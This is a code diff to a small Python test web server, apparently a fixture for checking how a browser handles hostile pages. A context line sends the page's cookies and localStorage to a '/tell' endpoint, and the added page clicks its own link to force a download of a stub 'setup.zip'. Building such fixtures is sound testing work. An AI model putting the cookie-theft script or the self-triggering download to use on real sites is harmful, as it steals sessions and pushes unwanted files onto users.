@@ -12,6 +12,13 @@ fetch('/tell?cookie=' + encodeURIComponent(document.cookie) + '&store=' + (local
 });
 </script></body></html>""".encode()
 
+# Сам скачивает файл со своей страницы. Ровный цвет сверху: окошко подсказки его закрыло бы.
+FILE = """<html lang="ru"><meta charset="utf-8"><body style="margin: 0; padding-top: 400px; background: #00c878">
+<a id="get" href="/setup.zip">Скачать</a><p id="text"></p><script>
+document.getElementById('text').append('текст '.repeat(200));
+setTimeout(() => document.getElementById('get').click(), 1000);
+</script></body></html>""".encode()
+
 
 class Site(http.server.BaseHTTPRequestHandler):
     def do_GET(self):
@@ -22,6 +29,10 @@ class Site(http.server.BaseHTTPRequestHandler):
             return self.answer(200, APP, "text/javascript; charset=utf-8")
         if self.path.startswith("/tell") or self.path == "/favicon.ico":
             return self.answer(200, b"", "text/plain")
+        if self.path == "/setup.zip":
+            return self.answer(200, b"PK\5\6" + b"\0" * 18, "application/zip")
+        if name == "file":
+            return self.answer(200, FILE)
         if name == "blank":
             return self.answer(200, b'<html lang="ru"><body><script src="/ad_header.js"></script></body></html>')
         if name == "refused":
